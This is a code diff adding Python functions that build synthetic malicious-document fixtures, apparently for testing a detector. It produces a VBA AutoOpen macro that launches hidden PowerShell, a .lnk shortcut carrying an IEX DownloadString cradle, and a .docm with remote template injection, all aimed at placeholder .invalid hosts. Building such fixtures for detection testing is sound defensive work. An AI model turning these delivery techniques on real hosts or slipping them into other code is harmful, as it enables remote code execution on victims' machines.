@@ -554,4 +554,140 @@ def build_java_spring_jar_fixture() -> bytes:
     return jar_buf.getvalue()
 
 
+def _build_minimal_ole2_vba_blob() -> bytes:
+    """Build a valid 4-sector MS-CFB (OLE2) container holding VBA storage, stream & macro strings."""
+    sec_size = 512
+    # Header (512B) + Sector 0 (FAT) + Sector 1 (Directory) + Sector 2 (VBA payload bytes)
+    buf = bytearray(sec_size * 4)
+    buf[0:8] = b"\xd0\xcf\x11\xe0\xa1\xb1\x1a\xe1"
+    struct.pack_into("<HHHH", buf, 24, 0x003E, 0x0003, 0xFFFE, 9)  # minor, major=3, byte_order, sec_shift=9 (512B)
+    struct.pack_into("<H", buf, 32, 6)  # mini_sec_shift=6 (64B)
+    struct.pack_into("<I", buf, 44, 1)  # num_fat_sectors=1
+    struct.pack_into("<I", buf, 48, 1)  # first_dir_sector=1
+    struct.pack_into("<I", buf, 56, 4096)  # mini_stream_cutoff
+    struct.pack_into("<I", buf, 60, 0xFFFFFFFE)  # first_minifat=ENDOFCHAIN
+    struct.pack_into("<I", buf, 68, 0xFFFFFFFE)  # first_difat=ENDOFCHAIN
+    # DIFAT[0] = sector 0, remaining 108 entries = FREESECT
+    struct.pack_into("<I", buf, 76, 0)
+    for i in range(1, 109):
+        struct.pack_into("<I", buf, 76 + i * 4, 0xFFFFFFFF)
+
+    # Sector 0 (offset 512): FAT
+    fat_off = sec_size
+    struct.pack_into("<III", buf, fat_off, 0xFFFFFFFD, 0xFFFFFFFE, 0xFFFFFFFE)
+    for i in range(3, 128):
+        struct.pack_into("<I", buf, fat_off + i * 4, 0xFFFFFFFF)
+
+    # Sector 1 (offset 1024): Directory entries (128B each)
+    def _dir_entry(slot: int, name: str, obj_type: int, start_sec: int = 0, stream_size: int = 0) -> None:
+        off = sec_size * 2 + slot * 128
+        raw_name = (name + "\x00").encode("utf-16-le")
+        buf[off : off + len(raw_name)] = raw_name
+        struct.pack_into("<H", buf, off + 64, len(raw_name))
+        buf[off + 66] = obj_type
+        buf[off + 67] = 1  # black
+        struct.pack_into("<III", buf, off + 68, 0xFFFFFFFF, 0xFFFFFFFF, 0xFFFFFFFF)
+        struct.pack_into("<II", buf, off + 116, start_sec, stream_size)
+
+    _dir_entry(0, "Root Entry", 5)
+    _dir_entry(1, "VBA", 1)
+    _dir_entry(2, "_VBA_PROJECT", 2, start_sec=2, stream_size=160)
+    _dir_entry(3, "Module1", 2, start_sec=2, stream_size=160)
+
+    # Sector 2 (offset 1536): synthetic VBA source tokens (benign RFC 2606)
+    vba_payload = (
+        b"Sub AutoOpen()\r\n"
+        b"  Set s = CreateObject(\"WScript.Shell\")\r\n"
+        b"  s.Run \"PowerShell -nop -w hidden https://macro.example.invalid/p.ps1\"\r\n"
+        b"End Sub\r\n"
+    )
+    buf[sec_size * 3 : sec_size * 3 + len(vba_payload)] = vba_payload
+    return bytes(buf)
+
+
+def build_lnk_delivery_fixture() -> bytes:
+    """Build a synthetic Windows MS-SHLLINK (.lnk) with hidden PowerShell LOLBin & TrackerDataBlock."""
+    header = bytearray(76)
+    header[0:20] = (
+        b"\x4c\x00\x00\x00"
+        b"\x01\x14\x02\x00\x00\x00\x00\x00\xc0\x00\x00\x00\x00\x00\x00\x46"
+    )
+    # HasLinkInfo (0x02) | HasArguments (0x20) | IsUnicode (0x80)
+    struct.pack_into("<I", header, 20, 0x000000A2)
+    struct.pack_into("<I", header, 24, 0x00000020)  # FILE_ATTRIBUTE_ARCHIVE
+    struct.pack_into("<I", header, 60, 7)  # SW_SHOWMINNOACTIVE
+
+    # LinkInfo block with LocalBasePath
+    local_path = b"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\x00"
+    common_suffix = b"\x00"
+    vol_id = struct.pack("<IIII", 16, 3, 0x12345678, 0)
+    vol_off = 28
+    local_off = vol_off + len(vol_id)
+    suffix_off = local_off + len(local_path)
+    li_size = suffix_off + len(common_suffix)
+    link_info = (
+        struct.pack("<IIIIIII", li_size, 28, 1, vol_off, local_off, 0, suffix_off)
+        + vol_id
+        + local_path
+        + common_suffix
+    )
+
+    # StringData: COMMAND_LINE_ARGUMENTS (UTF-16LE)
+    args_text = (
+        "-nop -w hidden -ep bypass -c "
+        "IEX (New-Object Net.WebClient).DownloadString('https://lure.example.invalid/stage2.ps1')"
+    )
+    args_bytes = struct.pack("<H", len(args_text)) + args_text.encode("utf-16-le")
+
+    # ExtraData: TrackerDataBlock (0xA0000003, 96 bytes)
+    tracker = bytearray(96)
+    struct.pack_into("<IIII", tracker, 0, 96, 0xA0000003, 88, 0)
+    machine = b"builder-win11"
+    tracker[16 : 16 + len(machine)] = machine
+    # Volume GUID (16B) at 32..48
+    tracker[32:48] = struct.pack("<IHH", 0x11223344, 0x5566, 0x4777) + b"\x88\x99\xaa\xbb\xcc\xdd\xee\xff"
+    # File Droid UUIDv1 (version=1 in time_hi_ver high nibble) with MAC de:ad:be:ef:12:34 at 48..64
+    tracker[48:64] = struct.pack("<IHH", 0xAABBCCDD, 0x1122, 0x11EE) + b"\x80\x01\xde\xad\xbe\xef\x12\x34"
+    # Birth droids mirror at 64..96
+    tracker[64:96] = tracker[32:64]
+
+    terminal = struct.pack("<I", 0)
+    return bytes(header) + link_info + args_bytes + bytes(tracker) + terminal
+
+
+def build_ooxml_maldoc_fixture() -> bytes:
+    """Build a synthetic OOXML .docm with remote template injection and OLE2 vbaProject.bin macros."""
+    content_types = (
+        b'<?xml version="1.0" encoding="UTF-8"?>'
+        b'<Types xmlns="http://schemas.openxmlformats.org/package/2006/content-types">'
+        b'<Default Extension="rels" ContentType="application/vnd.openxmlformats-package.relationships+xml"/>'
+        b'<Default Extension="xml" ContentType="application/xml"/>'
+        b'<Default Extension="bin" ContentType="application/vnd.ms-office.vbaProject"/>'
+        b"</Types>"
+    )
+    settings_rels = (
+        b'<?xml version="1.0" encoding="UTF-8"?>'
+        b'<Relationships xmlns="http://schemas.openxmlformats.org/package/2006/relationships">'
+        b'<Relationship Id="rId1" '
+        b'Type="http://schemas.openxmlformats.org/officeDocument/2006/relationships/attachedTemplate" '
+        b'Target="https://cdn.example.invalid/templates/invoice.dotm" TargetMode="External"/>'
+        b"</Relationships>"
+    )
+    document_xml = (
+        b'<?xml version="1.0" encoding="UTF-8"?>'
+        b'<w:document xmlns:w="http://schemas.openxmlformats.org/wordprocessingml/2006/main">'
+        b"<w:body><w:p><w:r><w:t>Synthetic Bench Invoice</w:t></w:r></w:p></w:body>"
+        b"</w:document>"
+    )
+
+    buf = BytesIO()
+    with zipfile.ZipFile(buf, "w", compression=zipfile.ZIP_STORED) as zf:
+        zf.writestr("[Content_Types].xml", content_types)
+        zf.writestr("word/document.xml", document_xml)
+        zf.writestr("word/_rels/settings.xml.rels", settings_rels)
+        zf.writestr("word/vbaProject.bin", _build_minimal_ole2_vba_blob())
+    return buf.getvalue()
+
+
+
 
